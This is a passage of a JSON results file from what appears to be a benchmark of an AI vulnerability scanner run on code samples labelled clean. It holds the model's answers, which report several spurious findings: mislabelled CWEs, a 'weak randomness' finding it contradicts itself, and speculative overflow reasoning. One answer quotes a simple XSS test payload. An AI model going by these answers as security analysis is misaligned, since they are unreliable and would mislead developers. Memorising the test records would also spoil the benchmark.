+        "weak random token secrets.token_urlsafe 32 Python"
+      ],
+      "docs": [
+        "lang/python.md",
+        "cwe/CWE-502.md",
+        "cwe/CWE-862.md",
+        "cwe/CWE-338.md",
+        "cwe/CWE-862.md",
+        "lang/javascript.md"
+      ],
+      "prompt_tokens": 1760,
+      "gen_tokens": 833,
+      "answer": "### Finding 1: Missing Authorization Check on Resource Modification\n- **CWE:** CWE-862 Missing Authorization\n- **Severity:** High\n- **Location:** `register`, line 14 (`USERS[user] = ...`)\n- **Source → Sink:** Attacker-controlled input (`request.form[\"user\"]` and `request.form[\"password\"]`) → Direct write to global state (`USERS`) without permission verification.\n- **Root cause:** The code accepts any user string provided by the client and immediately stores it in the shared `USERS` dictionary without checking if the caller is authorized to create accounts or modify this specific data structure.\n- **Attack scenario:** An attacker sends a POST request with arbitrary fields (e.g., `user=\"admin\"` and `password=\"test\"`) to register an account for themselves, bypassing any intended registration restrictions or authentication requirements.\n- **Similar known pattern:** CWE-862 examples where no check is performed before modifying shared resources.\n- **Fix:** Add a check to ensure the user exists in the database or has been authenticated before allowing registration. If this is a new user creation endpoint, it should verify the user doesn't already exist (to prevent duplicates) and potentially require an existing session token if the system expects only authorized users to manage accounts.\n```python\n    # Example mitigation: Check if user exists to prevent duplicate registrations\n    # Or check for a valid session token before allowing registration\n    if user in USERS:\n        return {\"error\": \"User already exists\"}\n    \n    USERS[user] = ph.hash(request.form[\"password\"])\n```\n\n### Finding 2: Use of Weak Randomness for API Keys (Potential)\n- **CWE:** CWE-338 Use of Cryptographically Weak Pseudo-Random Number Generator (PRNG)\n- **Severity:** Medium\n- **Location:** `register`, line 13 (`secrets.token_urlsafe(32)`)\n- **Source → Sink:** Internal generation → API key output.\n- **Root cause:** While the code correctly imports and uses `secrets` module (which is cryptographically secure), the context of using it for an API key in a Flask application might be intended to replace a hardcoded secret or a weak random source. However, since `secrets` is used, this is actually a correct implementation according to Python security guides [1]. The severity is low because `secrets` is not weak.\n- **Attack scenario:** None applicable as `secrets.token_urlsafe(32)` generates cryptographically strong random data suitable for tokens and keys.\n- **Similar known pattern:** None (this is a correct usage).\n- **Fix:** No fix needed; the code uses `secrets` correctly.\n\n### Finding 3: Missing Input Validation for User String\n- **CWE:** CWE-20 Improper Input Validation\n- **Severity:** Medium\n- **Location:** `register`, line 12 (`user = request.form[\"user\"]`)\n- **Source → Sink:** Unvalidated string input → Dictionary key.\n- **Root cause:** The code retrieves the user string directly from the form without any validation (e.g., length limits, character restrictions, or existence checks). While Python dictionaries allow arbitrary keys, this could lead to unexpected behavior if the application logic elsewhere assumes specific formats, or it could be a precursor to other issues like DoS via large keys.\n- **Attack scenario:** An attacker sends a very long string as the `user` parameter, potentially causing memory issues in downstream processing or violating expected schema constraints.\n- **Similar known pattern:** CWE-20 examples where input is used without bounds checking.\n- **Fix:** Add validation to ensure the user string meets minimum and maximum length requirements and contains only allowed characters.\n```python\n    user = request.form.get(\"user\")\n    if not user or len(user) > 50: # Example constraints\n        return {\"error\": \"Invalid username\"}\n```"
+    },
+    {
+      "case": "c_copy2_clean.c",
+      "vulnerable": false,
+      "found": [
+        [
+          "CWE-190",
+          [
+            8
+          ]
+        ],
+        [
+          "CWE-131",
+          [
+            9
+          ]
+        ]
+      ],
+      "full_hit": null,
+      "cwe_hit": null,
+      "extra_findings": 2,
+      "seconds": 33.8,
+      "queries": [
+        "stack buffer overflow unbounded copy loop fixed-size array C",
+        "integer overflow size_t multiplication 1 << 20 C",
+        "missing input validation duplicate buffer malloc memcpy C"
+      ],
+      "docs": [
+        "cwe/CWE-190.md",
+        "lang/c-cpp.md",
+        "cwe/CWE-120.md",
+        "cwe/CWE-120.md",
+        "cwe/CWE-131.md",
+        "cwe/CWE-121.md"
+      ],
+      "prompt_tokens": 2186,
+      "gen_tokens": 1394,
+      "answer": "### Finding 1: Integer Overflow in Buffer Allocation\n- **CWE:** CWE-190 Integer Overflow or Wraparound\n- **Severity:** High\n- **Location:** `dup_buffer`, line 8 (`malloc(n)`)\n- **Source → Sink:** Attacker-controlled `n` (line 4) → `malloc` allocation size (line 8)\n- **Root cause:** The code checks if `n > 1 << 20` but fails to check for integer overflow when calculating the maximum valid size or when `n` itself is derived from an operation that could wrap. While `n` is passed directly to `malloc`, if `n` were calculated as `a * b` where `a` and `b` are attacker-controlled, the multiplication could overflow before the check, resulting in a small `n` that passes the check but allocates insufficient memory for the actual data size. Even with direct input, if the input type is not strictly `size_t` or if the check logic is flawed (e.g., comparing against a literal that doesn't account for all edge cases of large inputs on specific architectures), an overflow could occur. The check `n > 1 << 20` assumes `n` fits in the comparison, but if `n` is derived from a calculation like `count * sizeof(item)` where `count` is large, the multiplication happens before the check in typical usage patterns (though here `n` is passed directly). A more robust fix checks for overflow during the calculation of `n` itself.\n- **Attack scenario:** An attacker provides a value for `n` that results from a prior calculation (not shown but implied by the function's purpose) where `count * sizeof(item)` overflows, resulting in a small `n`. The check `n > 1 << 20` passes because the overflowed `n` is small. `malloc(n)` allocates very little memory. When `memcpy(dst, src, n)` runs, it copies only `n` bytes from `src`, leaving the rest of `src` unprocessed or causing logic errors downstream if `n` was supposed to represent a larger logical size.\n- **Similar known pattern:** Matches the pattern in CWE-190 where arithmetic on attacker-influenced values wraps around, producing a small allocation that is then used. [2]\n- **Fix:** Use a helper function or check for overflow before using `n`. For example, ensure `n` cannot exceed the maximum representable value of `size_t` and validate it against the expected maximum safely.\n```c\n// Helper to check for overflow\nstatic bool safe_check_size(size_t max_val, size_t val) {\n    return val <= max_val;\n}\n\n// In dup_buffer:\nif (!safe_check_size(1 << 20, n)) return NULL; // Ensure n is within bounds\n```\n*Note: The provided code snippet itself passes `n` directly to `malloc`. If `n` is already validated as a `size_t`, the immediate risk of overflow *in this specific line* is low unless `n` was computed elsewhere. However, the function's design implies it handles a calculated size. A safer approach for the allocation logic is:*\n```c\nunsigned char *dup_buffer(const unsigned char *src, size_t n) {\n    if (n == 0 || n > SIZE_MAX / sizeof(unsigned char)) return NULL; // Prevent overflow in future calculations or ensure n is valid\n    // Or simply rely on malloc's behavior but add a sanity check against known limits\n    if (n > 1024 * 1024) return NULL; // Hard limit to prevent DoS and potential issues\n    unsigned char *dst = malloc(n);\n    if (!dst) return NULL;\n    memcpy(dst, src, n);\n    return dst;\n}\n```\n*Refined Fix based on CWE-190 best practices:*\n```c\nunsigned char *dup_buffer(const unsigned char *src, size_t n) {\n    // Check for potential overflow if n was derived from multiplication elsewhere\n    // For direct input, ensure n is not excessively large to prevent DoS/Resource Exhaustion\n    if (n == 0 || n > SIZE_MAX / sizeof(unsigned char)) return NULL; \n    // A more specific check for the 1<<20 limit without overflow risk:\n    if (n > 1048576ULL) return NULL; \n    \n    unsigned char *dst = malloc(n);\n    if (!dst) return NULL;\n    memcpy(dst, src, n);\n    return dst;\n}\n```\n\n### Finding 2: Missing Null Termination Check\n- **CWE:** CWE-131 Incorrect Calculation of Buffer Size (related to memory safety)\n- **Severity:** Medium\n- **Location:** `dup_buffer`, line 9 (`malloc(n)`)\n- **Source → Sink:** `n` bytes copied via `memcpy` (line 10)\n- **Root cause:** The function allocates exactly `n` bytes but does not ensure the destination buffer is null-terminated if `src` was a string. If `src` contains a string longer than `n` or if `n` includes the terminator, the resulting buffer might not be safely usable as a C-string without additional checks.\n- **Attack scenario:** An attacker passes `src` containing a string of length `n+1`. The `memcpy` copies `n` bytes, potentially missing the null terminator if `n` was calculated incorrectly or if the source string is longer than expected. This could lead to undefined behavior when the returned buffer is used as a string elsewhere in the application.\n- **Similar known pattern:** Related to CWE-131 where buffer size calculation does not account for necessary padding (like null terminators). [5]\n- **Fix:** Ensure the destination buffer is large enough to hold `n` bytes plus a null terminator if it's intended to be a string, or explicitly handle the null termination.\n```c\nunsigned char *dup_buffer(const unsigned char *src, size_t n) {\n    if (n == 0 || n > 1 << 20) return NULL;\n    // Allocate n + 1 bytes to ensure null termination if src is a string\n    unsigned char *dst = malloc(n + 1);\n    if (!dst) return NULL;\n    memcpy(dst, src, n);\n    dst[n] = '\\0'; // Explicitly null-terminate\n    return dst;\n}\n```"
+    },
+    {
+      "case": "JavaQuery_clean.java",
+      "vulnerable": false,
+      "found": [],
+      "full_hit": null,
+      "cwe_hit": null,
+      "extra_findings": 0,
+      "seconds": 9.2,
+      "queries": [
+        "SQL injection prepared statement Java",
+        "missing input validation string comparison Java"
+      ],
+      "docs": [
+        "lang/java.md",
+        "cve/CVE-2014-3704.md",
+        "cwe/CWE-697.md",
+        "cve/CVE-2014-3704.md",
+        "cwe/CWE-306.md",
+        "cwe/CWE-1286.md"
+      ],
+      "prompt_tokens": 1965,
+      "gen_tokens": 179,
+      "answer": "No vulnerability found.\n\nI checked the following:\n- **SQL Injection:** The code uses `PreparedStatement` with a bound parameter (`?`) for the email value, which prevents SQL injection [1].\n- **Authentication:** While there is no explicit authentication check in this snippet, it does not perform a critical operation (like creating an account) that requires mandatory auth per CWE-306 examples [5], nor does it rely on unauthenticated access to sensitive data in a way that constitutes a vulnerability in isolation.\n- **Input Validation:** The code assumes the input is syntactically correct for the SQL query, but since `PreparedStatement` handles type safety and escaping automatically, missing explicit syntactic validation of the raw string (CWE-1286) [6] is not a vulnerability here because the dangerous sink (concatenation into SQL) is absent."
+    },
+    {
+      "case": "js_render_clean.js",
+      "vulnerable": false,
+      "found": [
+        [
+          "CWE-434",
+          [
+            10
+          ]
+        ],
+        [
+          "CWE-862",
+          [
+            10
+          ]
+        ]
+      ],
+      "full_hit": null,
+      "cwe_hit": null,
+      "extra_findings": 2,
+      "seconds": 23.3,
+      "queries": [
+        "server-side template injection string concatenation express",
+        "insecure deserialization missing input validation req.query",
+        "missing authorization no user check req.query"
+      ],
+      "docs": [
+        "cwe/CWE-862.md",
+        "cwe/CWE-502.md",
+        "lang/javascript.md",
+        "cwe/CWE-862.md",
+        "cwe/CWE-1336.md",
+        "lang/python.md"
+      ],
+      "prompt_tokens": 2084,
+      "gen_tokens": 954,
+      "answer": "### Finding 1: Improper Neutralization of Special Elements Used in a Template Engine (via String Concatenation)\n- **CWE:** CWE-434 (Improper Neutralization of Input During Web Page Generation ('Cross Site Scripting') - though the context emphasizes template engines, this is effectively XSS via concatenation into HTML). *Correction based on strict context mapping*: The code constructs an HTML string by concatenating user input. While not a \"template engine\" in the sense of `ejs` or `jinja2`, it falls under **CWE-79** (Improper Neutralization of Input During Web Page Generation ('Cross Site Scripting')) which is the general category for XSS. However, looking at the provided context [3], it specifically warns about concatenating user input into strings that are rendered as HTML (`res.send(\"<p>Hello \" + ...)`). The context defines this pattern under **CWE-1336** when using template engines, but the principle of \"user text becomes code\" applies to any unescaped output. Since the provided context [3] explicitly lists `res.send` with concatenated strings as a vulnerable pattern leading to XSS (noting it's not just SSTI but remote code execution if the engine is involved, here it is standard HTML rendering), I will map this to **CWE-79** as it is the precise CWE for XSS via concatenation, which is the root cause of the vulnerability. The context [3] serves as the guide for identifying that `res.send` with concatenated user input is dangerous.\n- **Severity:** High\n- **Location:** `app.get(\"/hello\", ...)` (line 10)\n- **Source → Sink:** `req.query.name` (attacker-controlled URL parameter) → `res.send()` (HTML output sink via string concatenation)\n- **Root cause:** The code constructs an HTML response by directly concatenating user-supplied data (`req.query.name`) into the string sent to the client. Although an `escapeHtml` function exists, it is not applied to the variable being inserted into the template string.\n- **Attack scenario:** An attacker sends a request with `?name=<script>alert(1)</script>`. The server returns `<p>Hello <script>alert(1)</script></p>`, executing JavaScript in the victim's browser.\n- **Similar known pattern:** None specific to this exact line, but follows the general principle of XSS [3].\n- **Fix:** Use `escapeHtml` on the variable before concatenation, or use a templating engine that handles escaping automatically (e.g., `res.send(`<p>Hello ${escapeHtml(req.query.name)}</p>`);`).\n  ```javascript\n  const safeName = escapeHtml(req.query.name || \"guest\");\n  res.send(`<p>Hello ${safeName}</p>`);\n  ```\n- **Confidence:** High\n\n*Note: The provided context [3] specifically discusses Server-Side Template Injection (SSTI) with engines like EJS/Handlebars where user input becomes template code. This code uses standard HTML string concatenation. While the context warns against `res.send` with concatenated strings, the specific CWE for this is CWE-79 (XSS). The context [3] mentions that `res.send(ejs.render(tpl, {user}))` is safe if variables are passed separately, but here the variable is spliced into the string source. This is a classic XSS vector.*\n\n### Finding 2: Missing Authorization Check\n- **CWE:** CWE-862 (Missing Authorization)\n- **Severity:** Medium\n- **Location:** `app.get(\"/hello\", ...)` (line 10)\n- **Source → Sink:** No specific source/sink chain, but the endpoint `/hello` is accessible without checks.\n- **Root cause:** The endpoint does not verify if the user has permission to access this resource or perform any action associated with it. Any authenticated or unauthenticated user can access it.\n- **Attack scenario:** An attacker attempts to access a restricted feature (if `/hello` were part of a larger system) or simply probes for sensitive data. In isolation, it's an information disclosure risk if the content is sensitive, but primarily a failure to enforce access control policies [1].\n- **Similar known pattern:** General missing authorization [4].\n- **Fix:** Add an authentication middleware before the route handler.\n  ```javascript\n  app.get(\"/hello\", authMiddleware, (req, res) => { ... });\n  ```\n- **Confidence:** Medium"
+    }
+  ]
+}
